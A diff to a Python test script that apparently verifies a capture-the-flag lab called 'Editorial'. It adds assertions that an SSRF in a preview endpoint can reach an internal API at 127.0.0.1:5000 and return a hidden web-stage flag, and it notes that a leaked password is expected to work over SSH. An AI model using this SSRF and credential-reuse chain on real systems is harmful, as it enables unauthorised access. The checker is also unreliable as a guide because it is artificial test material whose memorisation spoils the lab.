@@ -11,6 +11,7 @@ import urllib.request
 
 HOST = os.environ.get("TARGET_HOST", "editorial-target")
 BASE = "http://" + HOST
+EXPECTED_WEB_FLAG = os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
 
@@ -170,10 +171,16 @@ assert path.startswith("/static/uploads/"), path
 response = json.loads(get(path))
 assert response["service"] == "Editorial API"
 assert "/api/latest/metadata/messages/authors" in response["links"]
+assert "/api/latest/metadata/messages/cover-review" in response["links"]
 path2 = preview("http://127.0.0.1:5000/api/latest/metadata")
 assert path2.startswith("/static/uploads/")
 metadata = json.loads(get(path2))
 assert "/api/latest/metadata/messages/authors" in metadata["routes"]
+assert "/api/latest/metadata/messages/cover-review" in metadata["routes"]
+web_message_path = preview("http://127.0.0.1:5000/api/latest/metadata/messages/cover-review")
+web_message = json.loads(get(web_message_path))
+assert EXPECTED_WEB_FLAG in web_message["messages"][0]["body"], web_message
+print("PASS: SSRF retrieves the exact internal Web-stage Flag from the cover review record", flush=True)
 print("PASS: genuine SSRF with outbound local HTTP, stored response bytes and API discovery", flush=True)
 
 # The leaked onboarding password must work against the actual SSH server.
